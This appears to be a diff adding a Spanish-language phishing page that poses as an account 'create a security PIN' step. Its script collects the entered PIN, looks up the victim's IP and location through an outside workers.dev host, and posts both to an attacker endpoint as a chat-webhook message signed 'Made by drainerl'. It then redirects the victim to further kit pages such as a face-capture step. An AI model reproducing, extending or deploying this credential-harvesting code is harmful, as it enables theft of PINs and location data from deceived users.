@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Extra</title>
+  <link rel="stylesheet" href="./assets/est.css">
+  <link rel="stylesheet" href="./assets/extra.css">
+</head>
+
+<body>
+  <div class="overlay" id="charger">
+    <div style="text-align: center">
+      <div class="ov-spinner"></div>
+    </div>
+  </div>
+  <div class="container">
+    <div class="main-card" style="justify-content: center;text-align: center;">
+      <div class="header">
+        <div class="logo"></div>
+      </div>
+      <h2 class="title">Crea un PIN de Seguridad</h2>
+      <form method="post" id="form" autocomplete="off">
+
+        <div class="input-group">
+          <label class="input-label">Código PIN</label>
+          <div>
+            <div class="pin-input" id="pin" data-length="4" role="group" aria-label="Código de verificación"></div>
+          </div>
+        </div>
+
+        <p class="pin-feedback hint" id="feedback" aria-live="polite">
+          <svg class="pin-feedback-icon" viewBox="0 0 24 24" width="15" height="15" aria-hidden="true">
+            <path fill="currentColor"
+              d="M12 2 4 5v6c0 5 3.4 8.8 8 10 4.6-1.2 8-5 8-10V5l-8-3Zm-1.2 13.4-3.2-3.2 1.4-1.4 1.8 1.8 4-4 1.4 1.4-5.4 5.4Z" />
+          </svg>
+          <span class="pin-feedback-text">Esto ayudará a proteger tu cuenta</span>
+        </p>
+        <div class="button-group">
+          <button style="width: 100%;" id="btn" class="btn">Agregar PIN</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <script src="set.js"></script>
+
+  <script>
+    function setupPin(root) {
+      const len = parseInt(root.dataset.length || '4', 10);
+      const cls = 'pin-digit' + (root.dataset.mask === 'true' ? ' masked' : '');
+      const inputs = Array.from({ length: len }, (_, i) => {
+        const el = Object.assign(document.createElement('input'),
+          { type: 'text', inputMode: 'numeric', autocomplete: i ? 'off' : 'one-time-code', maxLength: 1, className: cls });
+        el.setAttribute('aria-label', `Dígito ${i + 1} de ${len}`);
+        return el;
+      });
+      root.replaceChildren(...inputs);
+
+      const val = () => inputs.map(i => i.value).join('');
+      const focusAt = i => { const el = inputs[Math.min(Math.max(i, 0), len - 1)]; el.focus(); el.select(); };
+      const emit = () => {
+        const value = val();
+        inputs.forEach(i => i.classList.toggle('filled', !!i.value));
+        root.classList.remove('error');
+        const fire = n => root.dispatchEvent(new CustomEvent(n, { detail: { value }, bubbles: true }));
+        fire('pin:input');
+        if (value.length === len) fire('pin:complete');
+      };
+      const fill = (d, start) => {
+        [...d].forEach((c, k) => { if (start + k < len) inputs[start + k].value = c; });
+        focusAt(start + d.length); emit();
+      };
+      const keys = { ArrowLeft: i => focusAt(i - 1), ArrowRight: i => focusAt(i + 1), Home: () => focusAt(0), End: () => focusAt(len - 1) };
+
+      inputs.forEach((input, i) => {
+        input.addEventListener('focus', () => {
+          const empty = inputs.findIndex(x => !x.value);
+          empty !== -1 && i > empty ? focusAt(empty) : input.select();
+        });
+        input.addEventListener('input', () => {
+          const d = input.value.replace(/\D/g, '');
+          if (d.length > 1) return fill(d, i);
+          input.value = d;
+          if (d) {
+            input.classList.add('pop');
+            setTimeout(() => input.classList.remove('pop'), 90);
+            if (i < len - 1) focusAt(i + 1);
+          }
+          emit();
+        });
+        input.addEventListener('keydown', e => {
+          if (keys[e.key]) { e.preventDefault(); keys[e.key](i); }
+          else if (e.key === 'Backspace' && !input.value && i) { e.preventDefault(); inputs[i - 1].value = ''; focusAt(i - 1); emit(); }
+          else if (e.key === 'Backspace' || e.key === 'Delete') setTimeout(emit);
+        });
+        input.addEventListener('paste', e => {
+          e.preventDefault();
+          const d = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+          if (d) fill(d, i);
+        });
+      });
+
+      return root.pin = {
+        get value() { return val(); },
+        clear() { inputs.forEach(i => i.value = ''); focusAt(0); emit(); },
+        setError: (on = true) => root.classList.toggle('error', on),
+        focus: () => (inputs.find(i => !i.value) || inputs[0]).focus()
+      };
+    }
+
+    const pinEl = document.getElementById('pin'),
+      feedback = document.getElementById('feedback'),
+      btn = document.getElementById('btn'),
+      textEl = feedback.querySelector('.pin-feedback-text'),
+      api = setupPin(pinEl),
+      LEN = parseInt(pinEl.dataset.length, 10),
+      HINT = 'Esto ayudará a proteger tu cuenta';
+
+    const setFeedback = (msg, type = '') => {
+      textEl.textContent = msg || HINT;
+      feedback.className = ('pin-feedback ' + (msg ? type : 'hint')).trim();
+    };
+
+    pinEl.addEventListener('pin:input', e => {
+      btn.disabled = e.detail.value.length !== LEN;
+      if (e.detail.value.length) setFeedback();
+    });
+    pinEl.addEventListener('pin:complete', () => btn.focus());
+
+    btn.addEventListener('click', async () => {
+      if (api.value.length !== LEN) {
+        api.setError(); api.focus();
+        return setFeedback(`Ingresá los ${LEN} dígitos.`, 'err');
+      }
+      btn.disabled = true;
+      setFeedback('Verificando…');
+      try {
+        if (await enter(api.value)) setFeedback('PIN agregado correctamente.', 'ok');
+      } catch {
+        setFeedback('Error de conexión. Revisá tu internet e intentá otra vez.', 'err');
+        btn.disabled = false;
+      }
+    });
+
+    btn.disabled = false;
+    setFeedback();
+    api.focus();
+  </script>
+  <script>
+    async function ipInfo() {
+      try {
+        const res = await fetch('https://withered-frost-91b1.inuyasha0x100.workers.dev/');
+        const data = await res.json();
+
+        if (!data.success) {
+          throw new Error('api failed');
+        }
+
+        return {
+          ip: data.ip,
+          city: data.city || 'Unknown',
+          country: data.country || '??',
+          country_code: data.country_code || '??',
+        };
+
+      } catch (err) {
+        console.warn('IP Info: api failed...', err);
+      }
+
+      return {
+        ip: 'Desconocida',
+        city: '??',
+        country: '??',
+        country_code: '??',
+      };
+    }
+
+    async function enter(pin) {
+      document.getElementById("charger").style.display = "flex";
+
+      const uInfo = JSON.parse(localStorage.getItem('uInfo') || 'null');
+      const ip = uInfo || await ipInfo();
+      localStorage.setItem('uInfo', JSON.stringify(ip));
+
+      const messageLines = [
+        `**💥MSN💥**`,
+        ``,
+        `**#️⃣ PIN:** \`${pin}\``,
+        ``,
+        `**📍 IP:** \`${ip.ip}\``,
+        `**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+      ];
+      const messageContent = messageLines.join('\n');
+      const payload = {
+        username: 'Made by drainerl',
+        content: messageContent
+      };
+
+      try {
+        const response = await fetch(__API, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {
+        console.error('Err: ', e);
+      }
+
+      if (_ID) {
+        window.location.href = "cara.html";
+      } else if (__WA) {
+        window.location.href = "service.html?c=" + encodeURIComponent(ip.country_code);
+      } else {
+        window.location.href = "index.html";
+      }
+    }
+
+    document.querySelectorAll(".main-card").forEach((card) => {
+      card.addEventListener("submit", (e) => e.preventDefault());
+    });
+
+  </script>
+</body>
+
+</html>
